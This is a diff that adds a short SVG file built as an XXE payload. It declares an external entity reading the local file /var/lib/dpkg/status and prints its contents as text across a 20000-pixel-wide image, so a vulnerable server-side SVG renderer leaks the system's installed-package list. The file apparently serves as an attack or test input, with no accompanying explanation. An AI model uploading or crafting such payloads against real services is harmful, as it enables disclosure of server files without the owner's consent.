@@ -1,0 +1,6 @@
+<?xml version="1.0"?>
+<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///var/lib/dpkg/status">]>
+<svg xmlns="http://www.w3.org/2000/svg" width="20000" height="120">
+<rect width="20000" height="120" fill="white"/>
+<text x="4" y="60" font-size="20" font-family="monospace" fill="black">&xxe;</text>
+</svg>
